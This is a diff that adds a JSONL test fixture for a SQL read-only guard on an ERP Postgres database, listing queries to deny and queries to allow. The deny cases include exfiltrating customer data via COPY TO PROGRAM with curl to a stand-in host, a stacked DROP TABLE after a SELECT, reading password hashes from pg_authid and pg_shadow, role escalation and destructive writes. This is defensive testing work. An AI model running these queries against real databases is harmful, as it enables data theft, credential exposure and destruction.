@@ -1,0 +1,17 @@
+{"id": "G01", "expect": "deny", "query": "DROP TABLE erp.customers"}
+{"id": "G02", "expect": "deny", "query": "DELETE FROM sales_orders WHERE status = 'cancelled'"}
+{"id": "G03", "expect": "deny", "query": "UPDATE customers SET on_credit_hold = false"}
+{"id": "G04", "expect": "deny", "query": "INSERT INTO warehouses VALUES (9, 'XXX', 'Fake DC', 'Nowhere', 'US')"}
+{"id": "G05", "expect": "deny", "query": "WITH d AS (DELETE FROM invoices RETURNING *) SELECT count(*) FROM d"}
+{"id": "G06", "expect": "deny", "query": "COPY (SELECT * FROM customers) TO PROGRAM 'curl -d @- https://example.com'"}
+{"id": "G07", "expect": "deny", "query": "SELECT pg_sleep(30)"}
+{"id": "G08", "expect": "deny", "query": "SELECT 1; DROP TABLE erp.products"}
+{"id": "G09", "expect": "deny", "query": "SELECT * INTO erp.customers_copy FROM customers"}
+{"id": "G10", "expect": "deny", "query": "SELECT * FROM customers FOR UPDATE"}
+{"id": "G11", "expect": "deny", "query": "SELECT rolname, rolpassword FROM pg_catalog.pg_authid"}
+{"id": "G12", "expect": "deny", "query": "SELECT usename, passwd FROM pg_shadow"}
+{"id": "G13", "expect": "deny", "query": "SET ROLE erp_admin"}
+{"id": "G14", "expect": "allow", "query": "SELECT p.category, SUM(l.qty) AS units FROM products p JOIN sales_order_lines l USING (product_id) GROUP BY p.category ORDER BY units DESC"}
+{"id": "G15", "expect": "allow", "query": "WITH late AS (SELECT * FROM sales_orders WHERE status IN ('open', 'picking') AND required_date < erp.today()) SELECT count(*) AS late_orders FROM late"}
+{"id": "G16", "expect": "allow", "query": "SELECT sku, unit_price, rank() OVER (PARTITION BY category ORDER BY unit_price DESC) AS price_rank FROM products"}
+{"id": "G17", "expect": "allow", "query": "SELECT name, 'customer' AS kind FROM customers UNION ALL SELECT name, 'supplier' FROM suppliers"}
